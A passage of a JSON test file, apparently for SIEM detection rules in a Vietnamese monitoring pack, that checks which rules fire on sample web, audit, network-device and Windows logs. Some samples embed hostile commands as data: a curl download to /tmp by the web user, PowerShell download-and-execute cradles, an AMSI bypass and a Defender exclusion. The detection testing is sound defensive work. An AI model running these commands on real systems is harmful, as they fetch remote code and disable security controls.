+    "log": "type=SYSCALL msg=audit(1765700000.022:5022): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5022 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm=\"curl\" exe=\"/usr/bin/curl\" subj=unconfined key=\"vce_webexec\" type=EXECVE msg=audit(1765700000.022:5022): argc=4 a0=\"curl\" a1=\"-o\" a2=\"/tmp/x\" a3=\"http://203.0.113.9/x\" type=CWD msg=audit(1765700000.022:5022): cwd=\"/root\" type=PATH msg=audit(1765700000.022:5022): item=0 name=\"/usr/bin/curl\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.022:5022): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100722"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-web/web-login-brute-force-200-100741",
+  "events": [
+   {
+    "log": "10.66.0.200 - - [14/Dec/2026:10:00:00 +0700] \"POST /user/login?next=/ HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "repeat": 11,
+    "expect_all": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.200 - - [14/Dec/2026:10:00:00 +0700] \"POST /user/login?next=/ HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100741",
+     "level": 10,
+     "group": "authentication_failures"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-web/web-login-needs-same-source",
+  "events": [
+   {
+    "log": "10.66.0.140 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.141 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.142 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.143 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.144 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.145 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.146 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.147 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.148 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.149 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.150 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   },
+   {
+    "log": "10.66.0.151 - - [14/Dec/2026:10:00:00 +0700] \"POST /admin/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "100740",
+     "not_rule": [
+      "100741"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-web/get-login-page-is-not-attempt",
+  "events": [
+   {
+    "log": "10.66.0.200 - - [14/Dec/2026:10:00:00 +0700] \"GET /user/login HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "not_rule": [
+      "100740",
+      "100741"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-web/wp-login-still-stock-31509",
+  "events": [
+   {
+    "log": "10.66.0.200 - - [14/Dec/2026:10:00:00 +0700] \"POST /wp-login.php HTTP/1.1\" 200 4520 \"-\" \"python-requests/2.31\"",
+    "log_format": "apache",
+    "location": "/var/log/nginx/access.log",
+    "expect": {
+     "rule": "31509"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack/installed-linux-100790",
+  "events": [
+   {
+    "log": "type=USER msg=audit(1765700000.001:7001): pid=4242 uid=0 auid=1000 ses=3 subj=unconfined msg='text=vncybereye-pack pack=may-chu-linux version=1 result=ok rules=17 exe=\"/usr/sbin/auditctl\" hostname=srv01 addr=? terminal=pts/0 res=success'",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100790",
+     "level": 3,
+     "group": "pack_installed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack/installed-web-100791",
+  "events": [
+   {
+    "log": "type=USER msg=audit(1765700000.002:7002): pid=4242 uid=0 auid=1000 ses=3 subj=unconfined msg='text=vncybereye-pack pack=may-chu-web version=1 result=ok webuser=www-data exe=\"/usr/sbin/auditctl\" hostname=srv01 addr=? terminal=pts/0 res=success'",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100791",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack/install-failed-100792",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 srv01 vncybereye-pack[4242]: pack=may-chu-linux version=1 result=loi why=auditd-immutable",
+    "log_format": "syslog",
+    "location": "/var/log/syslog",
+    "expect": {
+     "rule": "100792",
+     "level": 8,
+     "not_rule": [
+      "100790"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack/syslog-line-cannot-fake-install",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 srv01 vncybereye-pack[42]: pack=may-chu-linux version=1 result=ok",
+    "log_format": "syslog",
+    "location": "/var/log/syslog",
+    "expect": {
+     "not_rule": [
+      "100790",
+      "100791",
+      "100792"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack/audit-user-msg-other-text-is-not-install",
+  "events": [
+   {
+    "log": "type=USER msg=audit(1765700000.003:7003): pid=4242 uid=0 auid=1000 ses=3 subj=unconfined msg='text=vncybereye-pack pack=may-chu-linuxx version=1 result=no  exe=\"/usr/sbin/auditctl\" hostname=srv01 addr=? terminal=pts/0 res=success'",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "not_rule": [
+      "100790",
+      "100791"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/mikrotik-login-ok",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "system,info,account user admin logged in from 10.0.0.5 via winbox",
+    "expect": {
+     "rule": "100750",
+     "level": 3,
+     "group": "network_device_pack"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/mikrotik-login-fail",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "system,error,critical login failure for user admin from 10.0.0.9 via ssh",
+    "expect": {
+     "rule": "100751",
+     "level": 5,
+     "group": "authentication_failed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/huawei-login-fail",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 2026 10:00:00 HUAWEI %%01SHELL/4/LOGINFAILED(s)[1]:Failed to login. (Ip=10.0.0.9, UserName=admin, Times=1, AccessType=SSH, VpnName=)",
+    "expect": {
+     "rule": "100751"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/draytek-login-fail",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 Vigor: [WEB] Admin login failed from 10.0.0.9 (incorrect password)",
+    "expect": {
+     "rule": "100751"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/huawei-login-ok",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 2026 10:00:00 HUAWEI %%01SHELL/5/LOGIN(l)[2]:User admin succeeded in logging in to VTY0. (UserType=SSH, IpAddress=10.0.0.5)",
+    "expect": {
+     "rule": "100750"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/mikrotik-config-changed",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "system,info filter rule changed by admin",
+    "expect": {
+     "rule": "100753",
+     "level": 6,
+     "group": "config_changed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/huawei-command-record",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 2026 10:00:00 HUAWEI %%01SHELL/5/CMDRECORD(s)[0]:Recorded command information. (Task=VT0, Ip=10.0.0.5, VpnName=, User=admin, AuthenticationMethod=\"Local-user\", Command=\"system-view\")",
+    "expect": {
+     "rule": "100754",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/huawei-command-reset",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 2026 10:00:00 HUAWEI %%01SHELL/5/CMDRECORD(s)[0]:Recorded command information. (Task=VT0, Ip=10.0.0.5, VpnName=, User=admin, AuthenticationMethod=\"Local-user\", Command=\"reset saved-configuration; factory default\")",
+    "expect": {
+     "rule": "100755",
+     "level": 10
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/mikrotik-user-added",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "system,info,account user backup2 added by admin",
+    "expect": {
+     "rule": "100756",
+     "level": 8,
+     "group": "account_changed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/generic-log-cleared",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 sw2 syslog: logs cleared by admin",
+    "expect": {
+     "rule": "100755"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/generic-reboot",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 ap3 kernel: system is rebooting now",
+    "expect": {
+     "rule": "100757",
+     "level": 6
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/generic-link-down",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 sw2 switch: port 7 link down",
+    "expect": {
+     "rule": "100758",
+     "level": 4
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/mikrotik-test-line",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "script,warning vncybereye-test",
+    "expect": {
+     "level": 3,
+     "group": "pack_installed",
+     "desc": "dòng thử"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/cisco-test-line",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "52: Dec 14 10:00:00: %SYS-2-LOGMSG: Message from 0(user id: admin): vncybereye-test",
+    "expect": {
+     "level": 3,
+     "group": "pack_installed",
+     "desc": "dòng thử"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/unknown-line-not-stored",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 sw2 dhcpd: lease 10.0.0.77 to aa:bb:cc:dd:ee:ff",
+    "expect": {
+     "rule": "100760",
+     "level": 2
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/cisco-login-fail-keeps-vendor-rule",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "47: Dec 14 10:00:00: %SEC_LOGIN-4-LOGIN_FAILED: Login failed [user: admin] [Source: 10.0.0.9] [localport: 22] [Reason: Login Authentication Failed] at 10:00:00 UTC Sun Dec 14 2026",
+    "expect": {
+     "rule": "4724",
+     "level": 9
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/fortigate-config-keeps-vendor-rule",
+  "log_format": "syslog",
+  "location": "192.168.1.1",
+  "events": [
+   {
+    "log": "date=2026-12-14 time=10:00:00 devname=\"FGT60\" devid=\"FGT60F000\" logid=\"0100044547\" type=\"event\" subtype=\"system\" level=\"information\" vd=\"root\" eventtime=1 logdesc=\"Object attribute configured\" user=\"admin\" ui=\"GUI(10.0.0.5)\" action=\"Edit\" cfgtid=1 cfgpath=\"firewall.policy\" cfgobj=\"3\" cfgattr=\"action[accept->deny]\" msg=\"Edit firewall.policy 3\"",
+    "expect": {
+     "rule": "81612"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/agent-file-is-not-a-device",
+  "log_format": "syslog",
+  "location": "/var/log/app.log",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 web01 app: login failure for user bob",
+    "expect": {
+     "not_rule": [
+      "100751",
+      "100760"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/agent-file-test-line-ignored",
+  "log_format": "syslog",
+  "location": "/var/log/syslog",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 web01 app: vncybereye-test",
+    "expect": {
+     "not_rule": [
+      "100793"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/brute-force-same-device",
+  "log_format": "syslog",
+  "events": [
+   {
+    "log": "system,error,critical login failure for user admin from 10.0.0.9 via ssh",
+    "location": "192.168.1.1",
+    "repeat": 4,
+    "expect_all": {
+     "not_rule": [
+      "100752"
+     ]
+    }
+   },
+   {
+    "log": "system,error,critical login failure for user admin from 10.0.0.9 via ssh",
+    "location": "192.168.1.2",
+    "repeat": 4,
+    "expect_all": {
+     "not_rule": [
+      "100752"
+     ]
+    }
+   },
+   {
+    "log": "system,error,critical login failure for user admin from 10.0.0.9 via ssh",
+    "location": "192.168.1.1",
+    "expect": {
+     "rule": "100752",
+     "level": 10
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/heartbeat-per-device",
+  "log_format": "syslog",
+  "events": [
+   {
+    "log": "Dec 14 10:00:00 sw2 dhcpd: lease 10.0.0.77",
+    "location": "192.168.1.1",
+    "repeat": 99,
+    "expect_all": {
+     "not_rule": [
+      "100761"
+     ]
+    }
+   },
+   {
+    "log": "Dec 14 10:00:00 sw2 dhcpd: lease 10.0.0.77",
+    "location": "192.168.1.2",
+    "repeat": 99,
+    "expect_all": {
+     "not_rule": [
+      "100761"
+     ]
+    }
+   },
+   {
+    "log": "Dec 14 10:00:00 sw2 dhcpd: lease 10.0.0.77",
+    "location": "192.168.1.1",
+    "expect": {
+     "rule": "100761",
+     "level": 3
+    }
+   },
+   {
+    "log": "Dec 14 10:00:00 sw2 dhcpd: lease 10.0.0.77",
+    "location": "192.168.1.1",
+    "expect": {
+     "rule": "100760"
+    }
+   }
+  ]
+ },
+ {
+  "name": "thiet-bi-mang/unknown-vendor-test-line",
+  "log_format": "syslog",
+  "location": "192.168.1.9",
+  "events": [
+   {
+    "log": "hello vncybereye-test",
+    "expect": {
+     "rule": "100793",
+     "group": "pack_installed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/installed-100770",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "VNCyberEye",
+       "eventID": "100",
+       "level": "4",
+       "channel": "Application",
+       "computer": "KETOAN-PC01",
+       "severityValue": "INFORMATION",
+       "message": "vncybereye-pack pack=may-tinh-windows version=1 result=ok",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "data": "vncybereye-pack pack=may-tinh-windows version=1 result=ok"
+      }
+     }
+    },
+    "expect": {
+     "rule": "100770",
+     "level": 3,
+     "group": "pack_installed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/install-failed-100771",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "VNCyberEye",
+       "eventID": "101",
+       "level": "2",
+       "channel": "Application",
+       "computer": "KETOAN-PC01",
+       "severityValue": "ERROR",
+       "message": "vncybereye-pack pack=may-tinh-windows version=1 result=loi why=auditpol",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {}
+     }
+    },
+    "expect": {
+     "rule": "100771",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/other-app-same-text-is-not-install",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "MyApp",
+       "eventID": "1",
+       "level": "4",
+       "channel": "Application",
+       "computer": "KETOAN-PC01",
+       "severityValue": "INFORMATION",
+       "message": "vncybereye-pack pack=may-tinh-windows version=1 result=ok",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {}
+     }
+    },
+    "expect": {
+     "not_rule": [
+      "100770",
+      "100771"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/ps-download-cradle-100772",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-PowerShell",
+       "eventID": "4104",
+       "level": "5",
+       "channel": "Microsoft-Windows-PowerShell/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "VERBOSE",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "messageNumber": "1",
+       "messageTotal": "1",
+       "scriptBlockText": "IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.9/a.ps1')",
+       "scriptBlockId": "5f0e7a9b-1c2d-4e5f-8a9b-0c1d2e3f4a5b",
+       "path": ""
+      }
+     }
+    },
+    "expect": {
+     "rule": "100772",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/ps-iwr-pipe-iex-100772",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-PowerShell",
+       "eventID": "4104",
+       "level": "5",
+       "channel": "Microsoft-Windows-PowerShell/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "VERBOSE",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "messageNumber": "1",
+       "messageTotal": "1",
+       "scriptBlockText": "iwr http://10.0.0.9/x.ps1 -UseBasicParsing | iex",
+       "scriptBlockId": "5f0e7a9b-1c2d-4e5f-8a9b-0c1d2e3f4a5b",
+       "path": ""
+      }
+     }
+    },
+    "expect": {
+     "rule": "100772"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/ps-defender-exclusion-100772",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-PowerShell",
+       "eventID": "4104",
+       "level": "5",
+       "channel": "Microsoft-Windows-PowerShell/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "VERBOSE",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "messageNumber": "1",
+       "messageTotal": "1",
+       "scriptBlockText": "Add-MpPreference -ExclusionPath C:\\Users\\Public",
+       "scriptBlockId": "5f0e7a9b-1c2d-4e5f-8a9b-0c1d2e3f4a5b",
+       "path": ""
+      }
+     }
+    },
+    "expect": {
+     "rule": "100772"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/ps-amsi-bypass-100772",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-PowerShell",
+       "eventID": "4104",
+       "level": "5",
+       "channel": "Microsoft-Windows-PowerShell/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "VERBOSE",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "messageNumber": "1",
+       "messageTotal": "1",
+       "scriptBlockText": "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)",
+       "scriptBlockId": "5f0e7a9b-1c2d-4e5f-8a9b-0c1d2e3f4a5b",
+       "path": ""
+      }
+     }
+    },
+    "expect": {
+     "rule": "100772"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/ps-normal-script-is-quiet",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-PowerShell",
+       "eventID": "4104",
+       "level": "5",
+       "channel": "Microsoft-Windows-PowerShell/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "VERBOSE",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "messageNumber": "1",
+       "messageTotal": "1",
+       "scriptBlockText": "Get-ChildItem C:\\Users\\an\\Documents | Where-Object Length -gt 1MB",
+       "scriptBlockId": "5f0e7a9b-1c2d-4e5f-8a9b-0c1d2e3f4a5b",
+       "path": ""
+      }
+     }
+    },
+    "expect": {
+     "not_rule": [
+      "100772"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/defender-rtp-off-100773",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Windows Defender",
+       "eventID": "5001",
+       "level": "4",
+       "channel": "Microsoft-Windows-Windows Defender/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "INFORMATION",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "product Name": "Microsoft Defender Antivirus"
+      }
+     }
+    },
+    "expect": {
+     "rule": "100773",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/defender-scan-off-100774",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Windows Defender",
+       "eventID": "5010",
+       "level": "3",
+       "channel": "Microsoft-Windows-Windows Defender/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "WARNING",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {}
+     }
+    },
+    "expect": {
+     "rule": "100774",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/defender-exclusion-100775",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Windows Defender",
+       "eventID": "5007",
+       "level": "4",
+       "channel": "Microsoft-Windows-Windows Defender/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "INFORMATION",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "oldValue": "",
+       "newValue": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\\C:\\Users\\Public = 0x0"
+      }
+     }
+    },
+    "expect": {
+     "rule": "100775",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/defender-other-config-is-not-exclusion",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Windows Defender",
+       "eventID": "5007",
+       "level": "4",
+       "channel": "Microsoft-Windows-Windows Defender/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "INFORMATION",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "oldValue": "",
+       "newValue": "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Signature Updates\\X = 0x1"
+      }
+     }
+    },
+    "expect": {
+     "not_rule": [
+      "100775"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/defender-malware-keeps-62123",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Windows Defender",
+       "eventID": "1116",
+       "level": "3",
+       "channel": "Microsoft-Windows-Windows Defender/Operational",
+       "computer": "KETOAN-PC01",
+       "severityValue": "WARNING",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "threatName": "Trojan:Win32/Wacatac",
+       "path": "file:_C:\\Users\\a\\x.exe"
+      }
+     }
+    },
+    "expect": {
+     "rule": "62123"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/added-to-administrators-stock-60154",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Security-Auditing",
+       "eventID": "4732",
+       "level": "0",
+       "channel": "Security",
+       "computer": "KETOAN-PC01",
+       "severityValue": "AUDIT_SUCCESS",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "targetUserName": "Administrators",
+       "targetSid": "S-1-5-32-544",
+       "memberSid": "S-1-5-21-1-1001",
+       "subjectUserName": "an"
+      }
+     }
+    },
+    "expect": {
+     "rule": "60154",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/added-to-rdp-group-stock-60179",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Security-Auditing",
+       "eventID": "4732",
+       "level": "0",
+       "channel": "Security",
+       "computer": "KETOAN-PC01",
+       "severityValue": "AUDIT_SUCCESS",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "targetUserName": "Remote Desktop Users",
+       "targetSid": "S-1-5-32-555",
+       "memberSid": "S-1-5-21-1-1001",
+       "subjectUserName": "an"
+      }
+     }
+    },
+    "expect": {
+     "rule": "60179"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/usb-storage-100777",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Security-Auditing",
+       "eventID": "6416",
+       "level": "0",
+       "channel": "Security",
+       "computer": "KETOAN-PC01",
+       "severityValue": "AUDIT_SUCCESS",
+       "message": "",
+       "systemTime": "2026-12-14T08:00:00.000Z"
+      },
+      "eventdata": {
+       "deviceDescription": "USB Mass Storage Device",
+       "className": "DiskDrive",
+       "classId": "{4d36e967-e325-11ce-bfc1-08002be10318}"
+      }
+     }
+    },
+    "expect": {
+     "rule": "100777",
+     "level": 6,
+     "group": "usb"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-windows/mouse-is-low-100778",
+  "log_format": "json",
+  "location": "EventChannel",
+  "events": [
+   {
+    "log": {
+     "win": {
+      "system": {
+       "providerName": "Microsoft-Windows-Security-Auditing",
+       "eventID": "6416",
